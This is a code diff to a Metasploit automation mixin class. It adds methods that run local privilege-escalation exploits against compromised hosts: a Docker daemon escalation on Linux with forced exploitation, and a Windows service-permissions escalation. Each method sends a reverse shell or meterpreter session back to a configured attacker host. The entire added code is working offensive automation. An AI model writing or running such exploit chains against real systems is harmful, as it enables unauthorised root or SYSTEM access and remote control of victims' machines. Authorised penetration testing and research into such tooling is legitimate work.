@@ -21,6 +21,7 @@ class MsfModuleMixin:
         import logging
 
         logger: logging.Logger
+        lhost: str
 
         def run_module(self, module_type: str, module_name: str, module_params: dict[str, Any], payload_name: str | None = None, payload_params: dict[str, Any] | None = None, forced_params: dict[str, Any] | None = None, run_with_console: bool = True, verbose: bool = False) -> Any: ...
         def get_session_id(self, result: str, rhost: str) -> str | None: ...
@@ -102,6 +103,28 @@ class MsfModuleMixin:
                         module_params = {'SESSION': session_id, 'target': 0}, # TODO: target maybe needs to be a property
                         payload_name = 'linux/x86/shell/bind_tcp',
                         payload_params = {'RHOST': rhost, 'LPORT': 8181},
+                )
+
+        return self.get_session_id(result, rhost)
+
+    def privesc_docker_daemon(self, rhost: str, session_id: Any) -> str | None:
+        result = self.run_module(
+                        module_type = 'exploit',
+                        module_name = 'linux/local/docker_daemon_privilege_escalation',
+                        module_params = {'SESSION': session_id, 'AutoCheck': False, 'ForceExploit': True, 'WritableDir': '/tmp'},
+                        payload_name = 'linux/x64/shell/reverse_tcp',
+                        payload_params = {'LHOST': self.lhost, 'LPORT': 8181},
+                )
+
+        return self.get_session_id(result, rhost)
+
+    def privesc_service_permissions(self, rhost: str, session_id: Any) -> str | None:
+        result = self.run_module(
+                        module_type = 'exploit',
+                        module_name = 'windows/local/service_permissions',
+                        module_params = {'SESSION': session_id, 'AGGRESSIVE': False},
+                        payload_name = 'windows/meterpreter/reverse_tcp',
+                        payload_params = {'LHOST': self.lhost, 'LPORT': 8182},
                 )
 
         return self.get_session_id(result, rhost)
